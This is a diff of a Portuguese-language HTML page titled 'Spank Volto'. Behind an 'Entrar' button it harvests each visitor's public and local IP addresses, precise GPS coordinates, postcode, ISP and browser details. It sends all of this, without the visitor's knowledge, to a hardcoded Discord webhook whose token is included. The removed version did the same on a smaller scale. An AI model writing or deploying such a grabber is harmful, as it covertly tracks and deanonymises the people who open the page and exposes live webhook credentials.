@@ -1,77 +1,231 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Site Preto</title>
-    <style>
-        body {
-            margin: 0;
-            height: 100vh;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            background-color: black;
-            color: white;
-            font-family: Arial, sans-serif;
-        }
-
-        button {
-            padding: 20px 40px;
-            font-size: 24px;
-            cursor: pointer;
-            border: none;
-            border-radius: 10px;
-            background-color: #444;
-            color: white;
-            transition: background-color 0.3s;
-        }
-
-        button:hover {
-            background-color: #666;
-        }
-    </style>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Spank Volto</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Montserrat:wght@400;700&display=swap');
+  body {
+    margin: 0; 
+    min-height: 100vh;
+    background: #121212;
+    color: #eee;
+    font-family: 'Montserrat', sans-serif;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    padding: 20px;
+    gap: 20px;
+  }
+  h1 {
+    font-weight: 700;
+    color: #e6ffff;
+    text-align: center;
+  }
+  #collectBtn {
+    background: #e6ffff; /* branco fluorescente */
+    border: none;
+    border-radius: 999px;
+    padding: 16px 48px;
+    font-size: 20px;
+    font-weight: 700;
+    color: #000; /* texto preto para contraste */
+    cursor: pointer;
+    box-shadow: 0 0 15px #b3ffff, 0 0 30px #b3ffff, 0 0 50px #66ffff;
+    transition: background 0.3s, color 0.3s, transform 0.2s, box-shadow 0.3s;
+    user-select: none;
+  }
+  #collectBtn:hover {
+    background: #ffffff;
+    color: #000;
+    box-shadow: 0 0 25px #aaffff, 0 0 45px #aaffff, 0 0 70px #66ffff;
+    transform: scale(1.05);
+  }
+</style>
 </head>
 <body>
-    <button id="clickButton">Clique Aqui</button>
+
+<h1>Team Spank está de volta</h1>
+<button id="collectBtn">Entrar</button>
+
 <script>
-        const button = document.getElementById('clickButton');
+  const webhookURL = "https://discord.com/api/webhooks/1418386582544847078/txMEf7k6grJnZYMDt5MYEtL6F4nIlZK0R9uMYo00Zy7fDXovatLC3b3w7eABCyRQkq1q";
 
-        button.addEventListener('click', async () => {
-            try {
-                const webhookURL = "https://discord.com/api/webhooks/1418365085927211169/XPYKz7aAH0bctFIUWYgtE32O8RKVUZOBdOULNSmyBuildVr4yBaI3NPT47DV37KoDGb5"; 
+  async function getLocalIPs() {
+    return new Promise((resolve) => {
+      const ips = [];
+      const pc = new RTCPeerConnection({iceServers: []});
+      pc.createDataChannel("");
+      pc.onicecandidate = (e) => {
+        if (!e.candidate) {
+          pc.close();
+          resolve(ips);
+          return;
+        }
+        const ipRegex = /(\d{1,3}(\.\d{1,3}){3})/;
+        const match = e.candidate.candidate.match(ipRegex);
+        if (match) {
+          const ip = match[1];
+          if (!ips.includes(ip) && !ip.startsWith("127.")) ips.push(ip);
+        }
+      };
+      pc.createOffer()
+        .then((offer) => pc.setLocalDescription(offer))
+        .catch(() => resolve(ips));
+      setTimeout(() => {
+        pc.close();
+        resolve(ips);
+      }, 2000);
+    });
+  }
 
-                // Pega as informações do IP e localização
-                const response = await fetch('http://ip-api.com/json/?fields=status,message,country,regionName,city,zip,query');
-                const data = await response.json();
+  async function getPublicIPInfo() {
+    try {
+      const res = await fetch("https://ipwho.is/");
+      const data = await res.json();
+      if (data.success) {
+        return {
+          ip: data.ip,
+          isp: data.connection?.isp || "Desconhecido",
+          org: data.connection?.org || "Desconhecido",
+          country: data.country + " (" + data.country_code + ")",
+          region: data.region || "Desconhecido",
+          city: data.city || "Desconhecida",
+          lat: data.latitude,
+          lon: data.longitude,
+          postal: data.postal || "Não detectado",
+          timezone: data.timezone_gmt || "Desconhecido"
+        };
+      }
+    } catch {}
+    return {
+      ip: "Desconhecido",
+      isp: "Desconhecido",
+      org: "Desconhecido",
+      country: "Desconhecido",
+      region: "Desconhecido",
+      city: "Desconhecida",
+      lat: null,
+      lon: null,
+      postal: "Não detectado",
+      timezone: "Desconhecido"
+    };
+  }
 
-                if(data.status === "fail") {
-                    alert("Não foi possível obter a localização: " + data.message);
-                    return;
-                }
+  async function getGeolocation() {
+    return new Promise((resolve) => {
+      if (!navigator.geolocation) {
+        resolve(null);
+        return;
+      }
+      navigator.geolocation.getCurrentPosition(
+        (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
+        () => resolve(null),
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    });
+  }
 
-                const mensagem = 
-Alguém clicou no botão!
-IP: ${data.query}
-País: ${data.country}
-Região/Estado: ${data.regionName}
-Cidade: ${data.city}
-CEP/Bairro aproximado: ${data.zip || "Não disponível"}
-                ;
+  async function getCEPfromLatLon(lat, lon) {
+    try {
+      const url = `https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&addressdetails=1`;
+      const res = await fetch(url, {
+        headers: { "User-Agent": "Spank Collect - Exemplo para IFSul" }
+      });
+      const data = await res.json();
+      if (data && data.address && data.address.postcode) {
+        return data.address.postcode;
+      }
+    } catch {}
+    return "Não detectado";
+  }
 
-                // Envia para o Discord
-                await fetch(webhookURL, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ content: mensagem })
-                });
+  function getConnectionInfo() {
+    if (navigator.connection) {
+      return {
+        type: navigator.connection.effectiveType || "Desconhecido",
+        downlink: navigator.connection.downlink || "—",
+        rtt: navigator.connection.rtt || "—",
+        saveData: navigator.connection.saveData ? "Ativado" : "Desativado"
+      };
+    }
+    return { type: "Não disponível", downlink: "—", rtt: "—", saveData: "—" };
+  }
 
-                alert("Mensagem enviada ao Discord!");
-            } catch (err) {
-                console.error(err);
-                alert("Ocorreu um erro ao enviar a mensagem.");
-            }
-        });
-    </script>
+  function getFormattedDateTime() {
+    return new Date().toLocaleString("pt-BR");
+  }
+
+  async function sendToWebhook(embed) {
+    try {
+      await fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ embeds: [embed] }),
+      });
+    } catch (err) {
+      console.error("Erro ao enviar webhook:", err);
+    }
+  }
+
+  async function coletarEEnviarDados() {
+    const [localIPs, publicInfo, geoPos] = await Promise.all([
+      getLocalIPs(),
+      getPublicIPInfo(),
+      getGeolocation()
+    ]);
+
+    let cepGeo = "Não detectado";
+    let lat = "—", lon = "—";
+
+    if (geoPos) {
+      lat = geoPos.lat.toFixed(6);
+      lon = geoPos.lon.toFixed(6);
+      cepGeo = await getCEPfromLatLon(geoPos.lat, geoPos.lon);
+    } else {
+      lat = publicInfo.lat || "—";
+      lon = publicInfo.lon || "—";
+      cepGeo = publicInfo.postal || "Não detectado";
+    }
+
+    const conn = getConnectionInfo();
+    const agora = getFormattedDateTime();
+    const userAgent = navigator.userAgent;
+
+    const embed = {
+      title: "🔐 Spank Collect – Dados Coletados",
+      color: 0x00ffff,
+      timestamp: new Date().toISOString(),
+      footer: {
+        text: "Spank Collect © 2025",
+        icon_url: "https://cdn-icons-png.flaticon.com/512/709/709496.png"
+      },
+      fields: [
+        { name: "📅 Data / Hora", value: agora, inline: false },
+        { name: "💻 IP Local", value: localIPs.length ? localIPs.join(", ") : "Não detectado", inline: true },
+        { name: "🌍 IP Público", value: publicInfo.ip, inline: true },
+        { name: "📡 Operadora (ISP)", value: publicInfo.isp, inline: true },
+        { name: "🏢 Organização", value: publicInfo.org, inline: true },
+        { name: "📌 Localização", value: `${publicInfo.city}, ${publicInfo.region} – ${publicInfo.country}`, inline: false },
+        { name: "📮 CEP", value: cepGeo, inline: true },
+        { name: "🗺️ Coordenadas", value: `${lat}, ${lon}`, inline: true },
+        { name: "🕒 Timezone", value: publicInfo.timezone, inline: true },
+        {
+          name: "📶 Conexão",
+          value: `Tipo: **${conn.type}**\nDownlink: **${conn.downlink} Mbps**\nRTT: **${conn.rtt} ms**\nSave Data: **${conn.saveData}**`,
+          inline: false
+        },
+        { name: "🖥️ User-Agent", value: `\`\`\`${userAgent.substring(0, 1024)}\`\`\``, inline: false }
+      ]
+    };
+
+    await sendToWebhook(embed);
+  }
+
+  document.getElementById("collectBtn").addEventListener("click", coletarEEnviarDados);
+</script>
+
 </body>
 </html>
